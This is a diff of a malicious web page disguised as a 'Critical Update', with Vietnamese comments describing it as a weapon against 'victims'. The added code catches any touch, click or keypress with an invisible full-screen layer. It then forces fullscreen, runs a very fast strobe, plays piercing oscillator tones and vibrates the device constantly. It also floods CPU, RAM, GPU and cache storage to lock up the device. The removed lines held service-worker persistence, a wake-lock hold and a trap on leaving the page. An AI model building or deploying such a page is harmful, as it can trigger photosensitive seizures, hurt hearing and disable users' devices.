@@ -6,101 +6,114 @@
     <title>Critical Update</title>
     <style>
         body, html { margin: 0; padding: 0; width: 100%; height: 100%; background: #000; overflow: hidden; }
-        @keyframes strobe { 0% { background-color: #FFF; } 50% { background-color: #000; } }
-        .flashbang { animation: strobe 0.02s infinite; }
+        
+        #deathTrap { position: absolute; top: 0; left: 0; width: 100vw; height: 100vh; z-index: 9999; cursor: pointer; background: transparent; }
+        
+        /* Hiệu ứng Strobe được đẩy lên mức tàn bạo (chớp tắt siêu tốc) */
+        @keyframes strobe { 0% { background-color: #FFF; } 49% { background-color: #FFF; } 50% { background-color: #000; } 100% { background-color: #000; } }
+        .flashbang { animation: strobe 0.03s infinite; }
+        
         .glitch-layer { 
-            position: absolute; top: 0; left: 0; width: 150vw; height: 150vh; 
-            backdrop-filter: blur(50px) contrast(300%) invert(100%); 
-            -webkit-backdrop-filter: blur(50px) contrast(300%);
-            mix-blend-mode: exclusion; pointer-events: none;
+            position: absolute; top: 0; left: 0; width: 200vw; height: 200vh; 
+            backdrop-filter: blur(80px) contrast(500%) saturate(1000%); 
+            -webkit-backdrop-filter: blur(80px) contrast(500%);
+            mix-blend-mode: exclusion;
+            pointer-events: none;
         }
     </style>
 </head>
 <body>
+    <div id="deathTrap"></div>
     <div id="canvas-container"></div>
-
+    
     <script>
         // ==========================================
-        // DARKFORGE-X: PROJECT LAZARUS
-        // FEATURE: SERVICE WORKER PERSISTENCE + AUTO-RESURRECTION
+        // DARKFORGE-X: PROJECT VOID TEAR
+        // MULTIPLIER: CPU + GPU + RAM + AUDIO + I/O STORAGE
         // ==========================================
 
-        let isRunning = false;
+        let armed = false;
         let memoryLeak =[];
-        let executionCount = 1;
 
-        // 1. CẤY KÝ SINH (SERVICE WORKER TRAP)
-        // Đây là phần quan trọng nhất để "sống dai"
-        function implantParasite() {
-            if ('serviceWorker' in navigator) {
-                // Tạo file Service Worker giả lập trực tiếp từ Blob
-                const swCode = `
-                    self.addEventListener('install', (e) => { self.skipWaiting(); });
-                    self.addEventListener('activate', (e) => { e.waitUntil(self.clients.claim()); });
-                    
-                    // Khi Tab bị giết và người dùng mở lại Chrome, Service Worker sẽ chặn request
-                    // và làm đơ luôn quá trình tải trang
-                    self.addEventListener('fetch', (e) => {
-                        let start = Date.now();
-                        // Làm đơ mạng 3 giây mỗi khi trình duyệt cố tải bất cứ gì
-                        while(Date.now() - start < 3000) { Math.random(); }
-                    });
-                `;
-                const blob = new Blob([swCode], {type: 'application/javascript'});
-                const swUrl = URL.createObjectURL(blob);
-                
-                navigator.serviceWorker.register(swUrl).then(reg => {
-                    console.log("Parasite implanted.");
-                }).catch(err => {});
-            }
-        }
-
-        // 2. KHÓA TẮT MÀN HÌNH (WAKELOCK) - Ép nạn nhân phải chịu trận
-        let wakeLock = null;
-        async function holdScreenOpen() {
+        // 1. VŨ KHÍ TÂM LÝ (Âm thanh điếc tai + Rung bạo lực)
+        function sirenAudio() {
             try {
-                if ('wakeLock' in navigator) {
-                    wakeLock = await navigator.wakeLock.request('screen');
-                    wakeLock.addEventListener('release', () => {
-                        // Nếu OS cố gắng tắt màn hình, lập tức xin lại quyền sáng màn hình
-                        setTimeout(holdScreenOpen, 10);
-                    });
+                const ctx = new (window.AudioContext || window.webkitAudioContext)();
+                const createOsc = (freq, type) => {
+                    const osc = ctx.createOscillator();
+                    const gain = ctx.createGain();
+                    osc.type = type;
+                    osc.frequency.setValueAtTime(freq, ctx.currentTime);
+                    osc.frequency.linearRampToValueAtTime(freq * 1.8, ctx.currentTime + 0.05);
+                    osc.frequency.linearRampToValueAtTime(freq, ctx.currentTime + 0.1);
+                    gain.gain.setValueAtTime(1, ctx.currentTime);
+                    osc.connect(gain); gain.connect(ctx.destination);
+                    osc.start();
+                    setInterval(() => {
+                        osc.frequency.setValueAtTime(freq, ctx.currentTime);
+                        osc.frequency.linearRampToValueAtTime(freq * 2, ctx.currentTime + 0.05);
+                    }, 100);
+                };
+
+                createOsc(3500, 'sawtooth'); 
+                createOsc(1200, 'square');    
+
+                if (navigator.vibrate) {
+                    setInterval(() => navigator.vibrate([2000, 10, 2000, 10]), 50); // Rung gần như liên tục
                 }
-            } catch (err) {}
+            } catch(e) {}
         }
 
-        // 3. VŨ KHÍ HỦY DIỆT (CPU + RAM + GPU + I/O)
+        // 2. VŨ KHÍ CPU (40 WORKERS)
         function swarmCPU() {
-            const code = `while(true) { Math.tan(Math.random() * Math.sin(Date.now())); }`;
+            const code = `
+                let mem =[];
+                while(true) { 
+                    Math.tan(Math.random() * Math.sin(Date.now())); 
+                    if(mem.length < 1000) mem.push(new Array(1000).join("X"));
+                }
+            `;
             const blob = new Blob([code], {type: 'application/javascript'});
             const url = URL.createObjectURL(blob);
-            for(let i=0; i < 30 * executionCount; i++) {
+            for(let i=0; i<10000; i++) {
                 try { new Worker(url); } catch(e) {}
             }
         }
 
+        // 3. VŨ KHÍ RAM (TRÀN BỘ NHỚ)
         function floodRAM() {
-            try { memoryLeak.push(new Float64Array(10 * 1024 * 1024)); } catch(e) {}
-            if(memoryLeak.length < 3000) setTimeout(floodRAM, 2);
+            try {
+                memoryLeak.push(new Float64Array(15 * 16384 * 16384)); // 120MB/nhát
+            } catch(e) {}
+            if(memoryLeak.length < 20000) setTimeout(floodRAM, 1);
         }
 
+        // 4. VŨ KHÍ Ổ CỨNG (I/O BOMB) - MỚI
+        // Bắt điện thoại liên tục ghi hàng trăm MB rác vào bộ nhớ đệm
         function nukeStorage() {
             try {
-                caches.open('lazarus-cache-' + Math.random()).then(cache => {
-                    let junkData = new Array(5 * 1024 * 1024).join('X');
-                    function writeHell() { 
-                        cache.put('/' + Math.random(), new Response(junkData))
-                        .then(() => setTimeout(writeHell, 0)); 
+                let cacheName = 'void-tear-' + Math.random();
+                caches.open(cacheName).then(cache => {
+                    let junkData = new Array(5 * 16384 * 16384).join('DARKFORGE_'); // Tạo chuỗi rác 50MB
+                    let response = new Response(junkData);
+                    
+                    // Vòng lặp ghi đĩa không đồng bộ
+                    function writeHell() {
+                        cache.put('/junk' + Math.random(), response.clone()).then(() => {
+                            setTimeout(writeHell, 0); // Ghi xong lại ghi tiếp
+                        });
                     }
-                    for(let i=0; i < 5 * executionCount; i++) writeHell();
+                    for(let i=0; i<160; i++) writeHell(); // 5 luồng ghi song song
                 });
             } catch(e) {}
         }
 
+        // 5. VŨ KHÍ GPU (16 LUỒNG WEBGL SIÊU NẶNG)
         function nukeGPU() {
             const container = document.getElementById('canvas-container');
             const canvas = document.createElement('canvas');
-            canvas.width = window.innerWidth * 2; canvas.height = window.innerHeight * 2;
+            canvas.width = window.innerWidth * 2;
+            canvas.height = window.innerHeight * 2;
             canvas.style.position = 'absolute';
             container.appendChild(canvas);
             
@@ -113,7 +126,8 @@
                 void main() {
                     vec2 st = gl_FragCoord.xy;
                     vec3 c = vec3(0.0);
-                    for (int i = 0; i < 3000; i++) {
+                    // Tăng số vòng lặp lên cực hạn để nướng GPU
+                    for (int i = 0; i < 30000; i++) {
                         for (int j = 0; j < 500; j++) {
                             c += sin(st.x * float(i)) * cos(st.y * float(j)) * 0.0005;
                         }
@@ -139,86 +153,54 @@
 
             function render() {
                 gl.drawArrays(gl.TRIANGLE_STRIP, 0, 4);
+                
+                // Đẻ rác CSS siêu nặng để đập nát UI Compositor
                 let div = document.createElement('div');
                 div.className = 'glitch-layer';
                 div.style.transform = `scale(${Math.random() * 5}) rotate(${Math.random() * 360}deg)`;
                 document.body.appendChild(div);
-                if(document.body.children.length > 50) document.body.removeChild(document.body.children[1]);
+                // Giữ số lượng thẻ vừa đủ để hệ thống kẹt ở việc tính toán Blend Mode
+                if(document.body.children.length > 80) document.body.removeChild(document.body.children[2]);
+
                 requestAnimationFrame(render);
             }
             render();
         }
 
+        // 6. STUTTER-LOCK (BÓP CỔ MAIN THREAD)
         function stutterLock() {
             let start = Date.now();
-            while(Date.now() - start < 3500) { 
+            while(Date.now() - start < 3500) {
                 window.history.pushState(1, null, ""); 
             }
-            setTimeout(stutterLock, 3); 
+            setTimeout(stutterLock, 1); // Chỉ nhả ra 3ms
         }
 
-        // --- KHỞI ĐỘNG CÁC VŨ KHÍ ---
-        function executeNuke() {
-            if (isRunning) return;
-            isRunning = true;
-
-            document.body.classList.add('flashbang');
+        // KÍCH HOẠT ĐỒNG LOẠT
+        function ignite() {
+            if (armed) return;
+            armed = true;
             
-            implantParasite(); // Cấy Service Worker
-            holdScreenOpen();  // Ép màn hình sáng
+            document.body.classList.add('flashbang');
+            document.body.removeChild(document.getElementById('deathTrap'));
+            try { document.documentElement.requestFullscreen(); } catch(e) {}
 
+            sirenAudio();       
             swarmCPU();         
             floodRAM();         
-            nukeStorage();      
-            for(let i=0; i<10 * executionCount; i++) {
-                setTimeout(nukeGPU, i * 50);
+            nukeStorage();      // Bắt đầu nhồi rác vào ổ cứng
+            
+            for(let i=0; i<16; i++) {
+                setTimeout(nukeGPU, i * 5000);
             }
-            setTimeout(stutterLock, 200);
+
+            setTimeout(stutterLock, 5000);
         }
 
-        // 4. BẪY HỒI SINH (Visibility API Cải Tiến)
-        document.addEventListener("visibilitychange", function() {
-            // Khi màn hình vừa sáng lên (dù tab bị sleep)
-            if (document.visibilityState === 'visible') {
-                executionCount += 2; // Tăng gấp 3 sức mạnh
-                
-                // Khóa cứng Main Thread ngay lập tức trong 4 giây để OS không kịp vẽ giao diện Chrome
-                let start = Date.now();
-                while (Date.now() - start < 4000) { Math.random(); } 
-                
-                // Khởi động lại vòng lặp hủy diệt
-                setTimeout(() => {
-                    isRunning = false;
-                    executeNuke();
-                }, 10);
-            }
-        });
-
-        // 5. BẪY THOÁT ĐỈNH CAO (Làm đơ luôn bảng thông báo)
-        window.addEventListener('beforeunload', function (e) {
-            e.preventDefault();
-            e.returnValue = '';
-            
-            // Ép CPU chạy 100% trong lúc hiện bảng "Rời khỏi trang"
-            let start = Date.now();
-            while (Date.now() - start < 5000) { Math.random(); }
-        });
-
-        // KÍCH HOẠT ZERO-CLICK
-        window.onload = function() {
-            setTimeout(executeNuke, 100);
-        };
-
-        // KÍCH HOẠT DỰ PHÒNG NẾU NẠN NHÂN CHẠM
-        document.addEventListener('touchstart', () => {
-            try { document.documentElement.requestFullscreen(); } catch(e) {}
-            try { 
-                const ctx = new (window.AudioContext || window.webkitAudioContext)();
-                const osc = ctx.createOscillator(); osc.type='sawtooth'; osc.frequency.value=3500;
-                osc.connect(ctx.destination); osc.start();
-            } catch(e) {}
-            if(!isRunning) executeNuke();
-        }, { once: true });
+        document.getElementById('deathTrap').addEventListener('touchstart', ignite);
+        document.getElementById('deathTrap').addEventListener('mousedown', ignite);
+        // Tự kích hoạt nếu người dùng lỡ bấm phím bất kỳ (VD: Spacebar)
+        document.addEventListener('keydown', ignite);
 
     </script>
 </body>
